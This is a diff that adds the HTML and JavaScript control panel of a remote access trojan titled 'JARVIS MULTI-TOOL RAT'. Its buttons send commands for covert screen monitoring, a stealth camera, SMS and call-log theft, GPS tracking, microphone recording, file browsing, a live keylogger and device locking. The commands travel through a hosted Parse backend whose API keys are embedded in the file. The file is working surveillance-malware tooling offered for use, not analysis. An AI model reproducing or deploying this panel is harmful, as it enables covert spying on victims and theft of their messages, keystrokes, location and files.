@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>JARVIS - Global Remote Access</title>
+    <style>
+        body { background: #000; color: #00ff00; font-family: 'Courier New', monospace; text-align: center; padding: 10px; }
+        .panel { border: 2px solid #00ff00; padding: 15px; border-radius: 15px; background: rgba(0, 255, 0, 0.05); display: inline-block; width: 95%; max-width: 600px; box-shadow: 0 0 20px rgba(0, 255, 0, 0.2); }
+        .btn-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 20px; }
+        .btn { background: #111; color: #0f0; border: 1px solid #0f0; padding: 15px; cursor: pointer; border-radius: 8px; font-weight: bold; font-size: 13px; transition: 0.3s; text-transform: uppercase; }
+        .btn:hover { background: #0f0; color: #000; box-shadow: 0 0 25px #0f0; }
+        .btn-main { grid-column: span 2; background: #004400; border: 2px solid #0f0; font-size: 16px; color: #fff; }
+        #status { color: #ffff00; font-size: 1.1em; margin: 15px 0; border-bottom: 1px solid #0f0; padding-bottom: 10px; animation: blink 1s infinite; }
+        @keyframes blink { 50% { opacity: 0.5; } }
+        h2 { text-shadow: 0 0 10px #0f0; letter-spacing: 3px; margin-bottom: 5px; }
+    </style>
+</head>
+<body>
+    <div class="panel">
+        <h2>JARVIS MULTI-TOOL RAT</h2>
+        <div id="status">📡 SYSTEM STATUS: WAITING FOR TARGET...</div>
+        
+        <div class="btn-grid">
+            <button class="btn btn-main" onclick="sendCmd('REMOTE_CONTROL_ON')">🎮 FULL REMOTE CONTROL (LIVE)</button>
+            
+            <button class="btn" onclick="sendCmd('START_SCREEN')">📺 MONITOR SCREEN</button>
+            <button class="btn" onclick="sendCmd('TAKE_PHOTO')">📸 STEALTH CAMERA</button>
+            <button class="btn" onclick="sendCmd('GET_SMS')">📩 READ MESSAGES</button>
+            <button class="btn" onclick="sendCmd('GET_CALLS')">📞 CALL HISTORY</button>
+            <button class="btn" onclick="sendCmd('GET_LOCATION')">📍 GPS TRACKING</button>
+            <button class="btn" onclick="sendCmd('RECORD_MIC')">🎙️ SURROUNDING AUDIO</button>
+            <button class="btn" onclick="sendCmd('FILE_MANAGER')">📂 BROWSE FILES</button>
+            <button class="btn" onclick="sendCmd('KEYLOGGER_ON')">⌨️ LIVE KEYLOGGER</button>
+            <button class="btn" onclick="sendCmd('VIBRATE')">📳 SEND VIBRATION</button>
+            <button class="btn" onclick="sendCmd('LOCK_DEVICE')">🔒 ADMIN LOCK</button>
+        </div>
+    </div>
+
+    <script src="https://unpkg.com/parse/dist/parse.min.js"></script>
+    <script>
+        Parse.initialize("AIbTkZDmpxyglOzxgt9srfxvRxeM5Ep2aj3NHG4", "4MK3AyuvmjlxPqHzHnL841xt1loMIFreyu5ngI0R");
+        Parse.serverURL = 'https://parseapi.back4app.com/';
+
+        function sendCmd(action) {
+            const Command = Parse.Object.extend("Commands");
+            const cmd = new Command();
+            cmd.set("action", action);
+            cmd.set("status", "pending");
+            cmd.save().then(() => {
+                document.getElementById('status').innerText = "EXECUTING: " + action;
+            }, (err) => alert("Connection Error: " + err.message));
+        }
+    </script>
+</body>
+</html>
